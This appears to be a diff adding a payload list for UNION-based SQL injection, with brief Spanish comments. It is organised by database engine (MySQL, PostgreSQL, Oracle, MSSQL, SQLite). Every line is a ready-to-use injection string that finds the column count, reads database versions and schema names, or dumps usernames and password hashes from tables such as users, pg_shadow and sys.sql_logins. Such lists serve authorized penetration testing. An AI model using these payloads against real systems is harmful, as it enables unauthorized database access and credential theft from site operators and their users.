@@ -1,0 +1,46 @@
+# SQL Injection - UNION Based
+# Se usan para extraer datos combinando el resultado con otra consulta SELECT.
+# Primero hay que determinar el numero de columnas (ORDER BY o UNION SELECT NULL,...)
+
+## --- Deteccion de numero de columnas ---
+' ORDER BY 1 --
+' ORDER BY 2 --
+' ORDER BY 3 --
+' ORDER BY 10 --
+' UNION SELECT NULL --
+' UNION SELECT NULL,NULL --
+' UNION SELECT NULL,NULL,NULL --
+' UNION SELECT NULL,NULL,NULL,NULL --
+
+## --- MySQL ---
+' UNION SELECT 1,2,3 -- -
+' UNION SELECT username,password,3 FROM users -- -
+' UNION SELECT table_name,2,3 FROM information_schema.tables -- -
+' UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users' -- -
+' UNION SELECT @@version,2,3 -- -
+' UNION SELECT user(),database(),3 -- -
+' UNION SELECT NULL,CONCAT(username,0x3a,password),NULL FROM users -- -
+
+## --- PostgreSQL ---
+' UNION SELECT NULL,version(),NULL --
+' UNION SELECT usename,passwd,3 FROM pg_shadow --
+' UNION SELECT table_name,2,3 FROM information_schema.tables --
+' UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users' --
+' UNION SELECT current_database(),current_user,3 --
+
+## --- Oracle ---
+' UNION SELECT NULL,banner,NULL FROM v$version --
+' UNION SELECT table_name,NULL,NULL FROM all_tables --
+' UNION SELECT column_name,NULL,NULL FROM all_tab_columns WHERE table_name='USERS' --
+' UNION SELECT username,password,NULL FROM all_users --
+' UNION SELECT NULL,NULL,NULL FROM dual --
+
+## --- MSSQL ---
+' UNION SELECT NULL,@@version,NULL --
+' UNION SELECT name,2,3 FROM sys.tables --
+' UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users' --
+' UNION SELECT NULL,CONCAT(name,0x3a,password_hash),NULL FROM sys.sql_logins --
+
+## --- SQLite ---
+' UNION SELECT NULL,sql,NULL FROM sqlite_master --
+' UNION SELECT name,2,3 FROM sqlite_master WHERE type='table' --
